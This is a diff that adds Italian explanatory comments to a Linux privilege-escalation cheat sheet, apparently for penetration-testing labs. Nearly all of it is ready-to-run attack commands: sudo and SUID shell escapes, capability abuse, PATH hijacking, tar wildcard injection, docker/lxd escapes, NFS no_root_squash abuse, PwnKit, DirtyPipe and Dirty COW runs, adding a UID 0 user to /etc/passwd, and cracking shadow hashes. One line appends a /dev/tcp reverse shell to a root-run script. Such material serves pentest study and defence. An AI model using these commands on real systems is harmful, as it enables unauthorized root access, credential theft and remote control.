@@ -2109,10 +2109,14 @@ Abuso di binari eseguibili via sudo (consulta sempre GTFOBins per il binario spe
 ```bash
 # 1. Mappa cosa puoi eseguire come root
 #> SEMPRE il primo comando di privesc: elenca i binari lanciabili via sudo, spesso la via più rapida a root
+#- sudo -l : elenca le regole sudo del tuo utente (cosa puoi eseguire e se serve password)
 sudo -l
 
 # 2. Shell dirette da binari comuni
 #> Se puoi eseguirne uno come root, questi binari aprono una shell root: cerca il tuo su GTFOBins
+#- vim -c ':!/bin/sh' : esegue un comando shell da dentro vim; less/find/awk/env/python3 fanno lo stesso
+#- find . -exec /bin/sh \; -quit : usa l'azione -exec per lanciare una shell e poi si ferma (-quit)
+#- awk 'BEGIN{system(...)}' : esegue un comando di sistema all'avvio dello script awk
 sudo vim -c ':!/bin/sh'
 sudo less /etc/profile   # poi: !/bin/sh
 sudo find . -exec /bin/sh \; -quit
@@ -2122,10 +2126,12 @@ sudo python3 -c 'import os;os.system("/bin/sh")'
 
 # 3. LD_PRELOAD / LD_LIBRARY_PATH se presenti in env_keep
 #> Se sudo preserva LD_PRELOAD, carichi una libreria tua che gira come root all'avvio del binario
+#- LD_PRELOAD=/tmp/shell.so : forza il caricamento della tua libreria prima del binario eseguito via sudo
 sudo LD_PRELOAD=/tmp/shell.so <binario>
 
 # 4. Sudo < 1.9.5p2 — Baron Samedit (CVE-2021-3156) heap overflow
 #> Bug in sudo stesso: su versioni vulnerabili dà root a chiunque, senza bisogno di regole sudo particolari
+#- sudoedit -s '\' <arg lungo> : -s abilita la shell mode; l'argomento malformato innesca l'overflow dell'heap
 sudoedit -s '\' $(python3 -c 'print("A"*1000)')   # vulnerabile se crash/segfault
 ```
 
@@ -2134,15 +2140,19 @@ Ricerca ed exploit di binari SUID e capabilities pericolose:
 ```bash
 # 1. Trova tutti i binari SUID/SGID
 #> I binari SUID girano come il proprietario (spesso root): cerca quelli non standard e verificali su GTFOBins
+#- -perm -4000 : trova i file con bit SUID (4000 in ottale)
+#- -perm -2000 : trova i file con bit SGID (2000 in ottale)
 find / -perm -4000 -type f 2>/dev/null
 find / -perm -2000 -type f 2>/dev/null
 
 # 2. Capabilities pericolose (cap_setuid, cap_dac_read_search)
 #> Alternativa moderna al SUID: una capability come cap_setuid su python/perl basta per diventare root
+#- getcap -r / : cerca ricorsivamente da / i binari con capabilities impostate
 getcap -r / 2>/dev/null
 
 # 3. Exploit cap_setuid su python/perl
 #> Se il binario ha cap_setuid, imposti UID 0 e apri una shell root direttamente
+#- os.setuid(0) : imposta l'UID a 0 (root) sfruttando la capability cap_setuid del binario
 /usr/bin/python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'
 
 # 4. cap_dac_read_search — leggi qualsiasi file (es. /etc/shadow)
@@ -2154,24 +2164,31 @@ Abuso di job schedulati e wildcard non quotate:
 ```bash
 # 1. Enumerazione cron di sistema e utente
 #> Cerca job schedulati che girano come root: uno script scrivibile o un path debole è privesc sicura
+#- cat /etc/crontab : mostra i job di sistema; ls -la /etc/cron.* le cartelle cron; crontab -l il crontab dell'utente
 cat /etc/crontab; ls -la /etc/cron.*; crontab -l
 
 # 2. Monitoraggio processi in tempo reale (cattura cron nascosti) con pspy
 #> Senza essere root, vedi i processi/cron che partono: scopre job pianificati non elencati in crontab
+#- ./pspy64 : monitora in tempo reale processi e cron senza bisogno di privilegi
 ./pspy64
 
 # 3. PATH hijacking — se lo script root chiama un binario senza path assoluto
 #> Se un job root chiama un comando senza percorso assoluto, metti un tuo binario prima nel PATH ed eseguilo come root
+#- echo ... > /tmp/<binario>; chmod +x : crea un binario fasullo col nome atteso dal job root
+#- export PATH=/tmp:$PATH : mette /tmp davanti al PATH, così viene trovato il tuo binario invece di quello reale
 echo -e '#!/bin/bash\nchmod +s /bin/bash' > /tmp/<binario>; chmod +x /tmp/<binario>; export PATH=/tmp:$PATH
 
 # 4. Wildcard injection con tar (script root fa 'tar * ' in dir scrivibile)
 #> Se un job root fa `tar *` in una cartella scrivibile, crei file-opzione che tar interpreta come flag ed esegui comandi
+#- file di nome '--checkpoint=1' e '--checkpoint-action=exec=...' : la wildcard * li passa a tar come opzioni
+#- checkpoint-action=exec=sh shell.sh : fa eseguire a tar il tuo script a un checkpoint
 echo 'chmod +s /bin/bash' > shell.sh
 echo "" > '--checkpoint=1'
 echo "" > '--checkpoint-action=exec=sh shell.sh'
 
 # 5. Script scrivibile eseguito da root — inietta reverse shell
 #> Se puoi scrivere su uno script lanciato da root, aggiungi una reverse shell e aspetta l'esecuzione
+#- echo '...' >> <script> : accoda (>>) una riga di reverse shell allo script eseguito da root
 echo 'bash -c "bash -i >& /dev/tcp/'$TUN0'/'$LPORT' 0>&1"' >> /path/writable_script.sh
 ```
 
@@ -2180,15 +2197,19 @@ Escalation tramite export NFS con no_root_squash (SUID binary da root):
 ```bash
 # 1. Conferma no_root_squash negli export remoti
 #> Con no_root_squash il root sul tuo PC resta root dentro la share: condizione necessaria per questo attacco
+#- showmount -e $IP : elenca gli export; cat /etc/exports mostra le opzioni (cerca no_root_squash)
 showmount -e $IP; cat /etc/exports
 
 # 2. Monta lo share da attaccante e crea un binario SUID root
 #> Da root locale crei nella share una bash SUID di proprietà di root: la vittima la vedrà come SUID root
+#- mount -t nfs -o nolock : monta la share NFS senza file locking
+#- chown root:root + chmod +s : rende la bash di proprietà di root e le imposta il bit SUID
 sudo mount -t nfs -o nolock $IP:/share /mnt/nfs
 cp /bin/bash /mnt/nfs/rootbash && sudo chown root:root /mnt/nfs/rootbash && sudo chmod +s /mnt/nfs/rootbash
 
 # 3. Sulla vittima: esegui il binario SUID per ottenere root
 #> Lanci la bash SUID appena creata con `-p` (mantiene i privilegi) e ottieni una shell root sul target
+#- bash -p : mantiene i privilegi effettivi (non li abbandona), dando una shell root grazie al bit SUID
 /share/rootbash -p
 ```
 
@@ -2197,14 +2218,19 @@ Escape e abuso di appartenenza ai gruppi docker/lxd:
 ```bash
 # 1. Gruppo docker — monta il filesystem host e diventa root
 #> Appartenere al gruppo docker = root: monti l'intero filesystem host nel container e fai chroot come root
+#- -v /:/mnt : monta la root dell'host in /mnt; --rm rimuove il container all'uscita; -it interattivo
+#- chroot /mnt sh : usa il filesystem host come root e apre una shell (sei root sull'host)
 docker run -v /:/mnt --rm -it alpine chroot /mnt sh
 
 # 2. Gruppo docker — immagine locale qualsiasi
 #> Stessa tecnica quando non c'è internet: riusa un'immagine già presente invece di scaricare alpine
+#- $(docker images -q | head -1) : usa l'ID della prima immagine già presente in locale
 docker run -v /:/mnt --rm -it $(docker images -q | head -1) chroot /mnt sh
 
 # 3. Gruppo lxd/lxc — monta root host in un container privilegiato
 #> Nel gruppo lxd: avvii un container privilegiato con il disco host montato dentro e lo modifichi come root
+#- lxc init ... -c security.privileged=true : crea un container privilegiato (senza isolamento UID)
+#- config device add ... source=/ path=/mnt/root recursive=true : monta la root dell'host nel container
 lxc image import ./alpine.tar.gz --alias privesc
 lxc init privesc r00t -c security.privileged=true
 lxc config device add r00t host-root disk source=/ path=/mnt/root recursive=true
@@ -2218,22 +2244,28 @@ Exploit kernel/local root frequenti su macchine datate:
 ```bash
 # 1. PwnKit — polkit pkexec (CVE-2021-4034), one-shot universale
 #> Bug in pkexec presente per anni in quasi tutte le distro: root affidabile se la patch non è stata applicata
+#- ./PwnKit : esegue l'exploit compilato; in alternativa compila il sorgente con gcc e lancialo
 ./PwnKit   # oppure gcc exploit e lancia
 
 # 2. DirtyPipe (CVE-2022-0847) — kernel 5.8–5.16, sovrascrive file read-only
 #> Falla del kernel che permette di scrivere su file di sola lettura: la usi per diventare root (es. su /etc/passwd)
+#- ./dirtypipe /etc/passwd : l'exploit sovrascrive il file di sola lettura indicato (qui inietta un utente root)
 ./dirtypipe /etc/passwd   # inietta utente root senza password
 
 # 3. Dirty COW (CVE-2016-5195) — kernel vecchi, race condition COW
 #> Classico su kernel datati: una race condition nel copy-on-write permette di sovrascrivere file root
+#- gcc -pthread ... -lcrypt : compila con supporto thread (race) e libreria crypt; poi ./dc esegue l'exploit
 gcc -pthread dirtycow.c -o dc -lcrypt && ./dc
 
 # 4. Verifica versione kernel e cerca exploit
 #> Prima di tutto: leggi la versione esatta del kernel e cerca se esiste un exploit locale pronto
+#- uname -a : stampa versione e architettura del kernel
+#- searchsploit linux kernel <ver> : cerca exploit per quella versione di kernel (cut estrae il numero)
 uname -a; searchsploit linux kernel $(uname -r | cut -d- -f1)
 
 # 5. Enumerazione automatica (conferma il vettore prima di sparare exploit)
 #> LinPEAS evidenzia in automatico tutti i vettori di privesc: usalo per scegliere, non sparare exploit a caso
+#- ./linpeas.sh | tee linpeas.txt : esegue LinPEAS mostrando l'output e salvandone una copia su file
 ./linpeas.sh | tee linpeas.txt
 ```
 
@@ -2242,20 +2274,27 @@ Caccia a credenziali locali ed escalation via file di sistema scrivibili:
 ```bash
 # 1. Grep ricorsivo di password nei file di config e history
 #> Le credenziali riusate sono la privesc più comune: cerca password in config, sorgenti e history di shell
+#- grep -r : ricorsivo; -i case-insensitive; -E regex estesa con le parole chiave dei segreti
+#- cat ~/.bash_history ~/.*_history : legge le history delle shell (a volte contengono password)
 grep -riE 'password|passwd|secret|api_key|token' /var/www /home /opt /etc 2>/dev/null
 cat ~/.bash_history ~/.*_history 2>/dev/null
 
 # 2. Chiavi SSH private lasciate in giro
 #> Una chiave privata trovata ti fa entrare come un altro utente (magari root) via SSH senza password
+#- find / -name 'id_rsa*' -o -name 'id_ed25519*' : cerca i tipici nomi di chiavi private SSH (-o = OR)
 find / -name 'id_rsa*' -o -name 'id_ed25519*' 2>/dev/null
 
 # 3. /etc/passwd scrivibile — aggiungi utente root con password nota
 #> Se /etc/passwd è scrivibile, aggiungi un utente con UID 0 e password nota: diventi root con un `su`
+#- openssl passwd -1 -salt htb : genera un hash MD5-crypt (compatibile con /etc/passwd) con salt fisso
+#- echo '...:0:0:...' >> /etc/passwd : aggiunge una riga utente con UID/GID 0 (equivalente a root)
 openssl passwd -1 -salt htb Password123   # genera hash
 echo 'hacker:<hash>:0:0:root:/root:/bin/bash' >> /etc/passwd && su hacker
 
 # 4. /etc/shadow leggibile — estrai e cracka l'hash di root
 #> Se riesci a leggere /etc/shadow, unisci passwd+shadow e cracka offline l'hash di root con rockyou
+#- unshadow /etc/passwd /etc/shadow : unisce i due file nel formato che john sa craccare
+#- john --wordlist=<file> : cracca l'hash risultante con la wordlist
 cat /etc/shadow; unshadow /etc/passwd /etc/shadow > hash.txt
 john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt
 ```
